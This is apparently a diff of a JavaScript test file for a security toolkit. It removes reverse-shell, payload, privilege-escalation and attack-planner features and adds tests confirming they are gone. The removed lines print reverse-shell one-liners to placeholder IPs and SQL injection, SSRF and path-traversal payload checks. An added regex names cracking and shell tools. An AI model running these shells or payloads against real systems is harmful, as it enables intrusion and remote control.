@@ -575,27 +575,23 @@ group("NX-011: published command reference is generated, not hand-kept");
   ok("commandCount matches the rows", built.commandCount === built.groups.reduce((n, g) => n + g.commands.length, 0));
 }
 
-group("NX-002 default posture: active commands need local target or authorization");
+group("NX-002 default posture: SSRF locality test (isLocalTarget) + the ACTIVE set");
 {
+  // proof-of-ownership wiring for the active commands is tested in test/defensive-only.test.js
   const DG = require("../lib/governance/default-guard");
   for (const t of ["127.0.0.1", "localhost", "10.1.2.3", "192.168.0.5", "172.16.9.9", "172.31.0.1", "::1", "app.internal", "box.local", "target.test", "169.254.1.1", "100.64.0.1"])
-    ok("local/private allowed: " + t, DG.guardActive("scan", t, {}).allow);
+    ok("local/private: " + t, DG.isLocalTarget(t));
   for (const t of ["1.2.3.4", "scanme.nmap.org", "8.8.8.8", "https://example.com/x", "target.com:8443", "172.32.0.1", "2001:4860:4860::8888"])
-    ok("remote refused without auth: " + t, !DG.guardActive("scan", t, {}).allow);
-  ok("remote allowed with --authorized", DG.guardActive("nmap", "1.2.3.4", { authorized: true }).allow);
-  ok("passive dns is never guarded here", DG.guardActive("dns", "8.8.8.8", {}).allow);
-  ok("passive whois is never guarded here", DG.guardActive("whois", "example.com", {}).allow);
+    ok("remote: " + t, !DG.isLocalTarget(t));
   eq("hostOf strips scheme/userinfo/port/path", DG.hostOf("https://user@Example.com:8443/a/b?x"), "example.com");
   ok("IPv6 loopback is local", DG.isLocalTarget("::1"));
   ok("all of fe80::/10 link-local and fec0::/10 site-local are local, ff00:: multicast is not", DG.isLocalTarget("http://[fe90::1]/") && DG.isLocalTarget("http://[febf::1]/") && DG.isLocalTarget("http://[fec0::1]/") && DG.isLocalTarget("http://[feff::1]/") && !DG.isLocalTarget("http://[ff02::1]/") && !DG.isLocalTarget("http://[fe0::1]/"));
   ok("public IPv6 is remote", !DG.isLocalTarget("2001:4860:4860::8888"));
   ok("a public DNS resolver is remote, not local", !DG.isLocalTarget("8.8.8.8"));
   // subrecon is an ACTIVE verb (engagement-gate classifies it cls:"scan"): it
-  // brute-forces subdomains against the target, so it must obey the same gate.
+  // probes every discovered subdomain, so it must obey the same gate.
   ok("subrecon is in the ACTIVE set", DG.ACTIVE.has("subrecon"));
-  ok("subrecon against a remote target is refused without auth", !DG.guardActive("subrecon", "target.com", {}).allow);
-  ok("subrecon against a remote target is allowed with --authorized", DG.guardActive("subrecon", "target.com", { authorized: true }).allow);
-  ok("subrecon against a local target is allowed", DG.guardActive("subrecon", "127.0.0.1", {}).allow);
+  ok("the ACTIVE set is scan, nmap, nuclei, fuzz, subrecon", [...DG.ACTIVE].sort().join(",") === "fuzz,nmap,nuclei,scan,subrecon");
 }
 
 group("NX dispatch gates: every shell-running tool is screened, not just run_command");
@@ -1088,9 +1084,7 @@ group("command registry (batch 1)");
     ok("jwt flags alg=none", CMD_MAP.jwt.run({ rest: [none], c: plain }).includes("warning: alg=none"));
     ok("jwt rejects non-JWT with usage", CMD_MAP.jwt.run({ rest: ["not-a-jwt"], c: plain }).includes("not a valid JWT"));
   }
-  eq("revshell bash exact", CMD_MAP.revshell.run({ rest: ["bash", "10.10.14.7", "4444"], c: plain }), "bash -i >& /dev/tcp/10.10.14.7/4444 0>&1");
-  ok("revshell defaults (no args) -> bash/10.0.0.1/4444", CMD_MAP.revshell.run({ rest: [], c: plain }) === "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1");
-  ok("revshell unknown lang falls back to bash", CMD_MAP.revshell.run({ rest: ["zzz", "1.2.3.4", "9001"], c: plain }).startsWith("bash -i"));
+  ok("revshell is gone from the registry", !Object.prototype.hasOwnProperty.call(CMD_MAP, "revshell"));
   eq("status 404 (plain)", CMD_MAP.status.run({ rest: ["404"], c: plain }), "404 Not Found  · 4xx client error");
   ok("status unknown code -> usage", CMD_MAP.status.run({ rest: ["999"], c: plain }).includes("unknown status code"));
   ok("dorks builds a block per dork + h1", (() => { const s = CMD_MAP.dorks.run({ rest: ["example.com"], c: plain }); return s.includes("Google dorks for example.com") && s.includes("google.com/search?q=") && s.includes(encodeURIComponent("site:example.com")); })());
@@ -1407,20 +1401,10 @@ group("hashing + password gen");
 group("cheat-sheets");
 {
   const { CHEATS, cheatTopics } = require("../lib/toolkit/cheats");
-  eq("expected topics present", cheatTopics().sort(), ["cracking", "nmap", "privesc", "shells", "transfer", "web", "windows"]);
+  eq("only the audit topics remain (no shells, privesc, cracking, transfer, windows)", cheatTopics().sort(), ["nmap", "web"]);
   ok("every topic has a non-empty string-array", cheatTopics().every((t) => Array.isArray(CHEATS[t]) && CHEATS[t].length > 0 && CHEATS[t].every((l) => typeof l === "string" && l.length)));
   ok("nmap cheats mention nmap", CHEATS.nmap.every((l) => l.includes("nmap")));
-  ok("privesc includes the SUID find", CHEATS.privesc.some((l) => l.includes("-perm -4000")));
-}
-
-group("payload library");
-{
-  const { PAYLOADS_CLI, payloadClasses } = require("../lib/toolkit/payloads");
-  eq("expected classes present", payloadClasses().sort(), ["cmdi", "lfi", "sqli", "ssrf", "ssti", "xss"]);
-  ok("every class has a non-empty string array", payloadClasses().every((c) => Array.isArray(PAYLOADS_CLI[c]) && PAYLOADS_CLI[c].length > 0 && PAYLOADS_CLI[c].every((p) => typeof p === "string" && p.length)));
-  ok("sqli includes the canonical tautology", PAYLOADS_CLI.sqli.includes("' OR '1'='1"));
-  ok("ssrf includes the cloud metadata endpoint", PAYLOADS_CLI.ssrf.some((p) => p.includes("169.254.169.254")));
-  ok("lfi includes an etc/passwd traversal", PAYLOADS_CLI.lfi.some((p) => p.includes("etc/passwd")));
+  ok("no cracking or exploitation tool in any sheet", !Object.values(CHEATS).some((ls) => ls.some((l) => /hashcat|john|hydra|sqlmap|\/dev\/tcp|nc -l|secretsdump|evil-winrm/.test(l))));
 }
 
 group("google dork builder");
@@ -1444,17 +1428,6 @@ group("http status reference");
   eq("statusInfo trims whitespace", statusInfo("  404 "), { code: "404", text: "Not Found", class: "4xx client error" });
   ok("statusInfo unknown/empty → null", statusInfo("999") === null && statusInfo("") === null && statusInfo("abc") === null && statusInfo(null) === null);
   ok("statusClass boundaries", statusClass(199) === "1xx informational" && statusClass(200) === "2xx success" && statusClass(399) === "3xx redirect" && statusClass(500) === "5xx server error" && statusClass(600) === "");
-}
-
-group("reverse-shell payloads");
-{
-  const { SHELLS, revshell, shellLangs } = require("../lib/toolkit/revshell");
-  ok("langs present", shellLangs().length >= 7 && shellLangs().includes("bash") && shellLangs().includes("powershell"));
-  eq("bash exact", revshell("bash", "10.10.14.7", "4444"), "bash -i >& /dev/tcp/10.10.14.7/4444 0>&1");
-  eq("nc exact", revshell("nc", "10.10.14.7", "4444"), "nc -e /bin/sh 10.10.14.7 4444");
-  ok("ip + port interpolated into every payload", shellLangs().every((l) => { const s = revshell(l, "1.2.3.4", "9001"); return s.includes("1.2.3.4") && s.includes("9001"); }));
-  ok("unknown lang falls back to bash", revshell("nope", "5.6.7.8", "1234") === revshell("bash", "5.6.7.8", "1234"));
-  ok("SHELLS entries are builder functions", Object.values(SHELLS).every((f) => typeof f === "function"));
 }
 
 group("hexdump");
@@ -3548,16 +3521,10 @@ ok("shouldCheck: first launch runs; throttled within 4h; runs after", shouldChec
 
   group("nexus engines — prototype-key / malformed-input safety (external fields)");
   {
-    const ap = require("../lib/nexus/attack-planner");
     const rg = require("../lib/nexus/report-generator");
     const npx = require("../lib/nexus/nmap-parser");
     const noThrow = (fn) => { try { fn(); return true; } catch (_) { return false; } };
-    // attack-planner: a service named "constructor" must not resolve the inherited Object fn
-    ok("findServicePlaybook('constructor') -> null", ap.findServicePlaybook("constructor") === null);
-    ok("suggestNextStep with a 'constructor' service does not crash", noThrow(() =>
-      ap.suggestNextStep({ accessLevel: "none", vulnerabilities: [{ service: "constructor", confirmed: true, severity: "high" }] })));
-    ok("suggestNextStep severity sort tolerates '__proto__' severity", noThrow(() =>
-      ap.suggestNextStep({ accessLevel: "none", vulnerabilities: [{ service: "ssh", confirmed: true, severity: "__proto__" }, { service: "ftp", confirmed: true, severity: "high" }] })));
+    ok("the attack planner (exploitation playbooks) is gone", !fs.existsSync(path.join(__dirname, "..", "lib", "nexus", "attack-planner.js")));
     // report-generator: a "constructor" severity must not poison the numeric risk score
     {
       const r = rg.calculateOverallRisk([{ severity: "constructor" }, { severity: "high" }]);
